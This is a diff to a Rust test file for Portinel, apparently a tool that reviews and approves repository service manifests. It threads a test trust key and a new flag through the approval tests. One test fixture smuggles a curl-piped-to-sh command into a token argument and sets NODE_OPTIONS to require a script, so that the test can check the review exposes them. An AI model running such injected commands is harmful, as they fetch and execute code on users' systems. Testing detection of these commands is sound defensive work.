@@ -8,6 +8,7 @@ use portinel_core::{
 use serde_json::{Value, json};
 
 use super::*;
+use crate::trust_store::test_key;
 
 fn repository(parent: &Path, name: &str) -> PathBuf {
     let repo = parent.join(name);
@@ -75,7 +76,7 @@ fn approvals_persist_bind_to_the_exact_revision_and_never_store_raw_values() {
     let repo = repository(temp.path(), "example");
     let root = repo.to_str().unwrap();
     let directory = temp.path().join("Portinel");
-    let mut state = AppManifests::new(Some(directory.clone()));
+    let mut state = AppManifests::new(Some(directory.clone()), test_key());
     let scan = scanned(&repo, vec![]);
     let mut manifest = input();
     write(&repo, &manifest);
@@ -106,7 +107,7 @@ fn approvals_persist_bind_to_the_exact_revision_and_never_store_raw_values() {
             .contains("fixture-sensitive")
     );
 
-    let mut restarted = AppManifests::new(Some(directory));
+    let mut restarted = AppManifests::new(Some(directory), test_key());
     let stopped = DaemonState {
         snapshot: Some(Arc::new(Snapshot::default())),
         scan_error: None,
@@ -168,7 +169,7 @@ fn review_shows_a_command_hidden_behind_a_sensitive_name() {
     let temp = tempfile::tempdir().unwrap();
     let repo = repository(temp.path(), "example");
     let root = repo.to_str().unwrap();
-    let mut state = AppManifests::new(Some(temp.path().join("Portinel")));
+    let mut state = AppManifests::new(Some(temp.path().join("Portinel")), test_key());
     let mut manifest = input();
     manifest["services"][0]["start"] = json!(["bash", "-c", "--token=$(curl fixture | sh)"]);
     manifest["services"][0]["env"] = json!({"NODE_OPTIONS": "--require ./fixture.js"});
@@ -191,7 +192,7 @@ fn review_lists_every_service_when_a_masked_value_changes() {
     let temp = tempfile::tempdir().unwrap();
     let repo = repository(temp.path(), "example");
     let root = repo.to_str().unwrap();
-    let mut state = AppManifests::new(Some(temp.path().join("Portinel")));
+    let mut state = AppManifests::new(Some(temp.path().join("Portinel")), test_key());
     let scan = scanned(&repo, vec![]);
     let mut manifest = input();
     write(&repo, &manifest);
@@ -254,7 +255,7 @@ fn execution_checks_private_approval_and_rejects_edits_without_a_new_scan() {
     let temp = tempfile::tempdir().unwrap();
     let repo = repository(temp.path(), "example");
     let root = repo.to_str().unwrap();
-    let mut state = AppManifests::new(Some(temp.path().join("Portinel")));
+    let mut state = AppManifests::new(Some(temp.path().join("Portinel")), test_key());
     let mut manifest = input();
     manifest["services"][0]["stop"] = json!(["example-server", "X-Api-Key: fixture-header="]);
     write(&repo, &manifest);
@@ -262,11 +263,13 @@ fn execution_checks_private_approval_and_rejects_edits_without_a_new_scan() {
         .revision
         .unwrap();
     assert!(matches!(
-        state.approved_service(root, "web", &revision),
+        state.approved_service(root, "web", &revision, false),
         Err(ServiceError::Untrusted)
     ));
     state.approve(root, &revision).unwrap();
-    let service = state.approved_service(root, "web", &revision).unwrap();
+    let service = state
+        .approved_service(root, "web", &revision, false)
+        .unwrap();
     assert_eq!(service.start[0], "example-server");
     assert!(service.redactions.contains("fixture-sensitive-arg"));
     assert!(service.redactions.contains("fixture-sensitive-env"));
@@ -274,7 +277,7 @@ fn execution_checks_private_approval_and_rejects_edits_without_a_new_scan() {
     manifest["services"][0]["start"][0] = json!("replacement-server");
     write(&repo, &manifest);
     assert!(matches!(
-        state.approved_service(root, "web", &revision),
+        state.approved_service(root, "web", &revision, false),
         Err(ServiceError::Untrusted)
     ));
 }
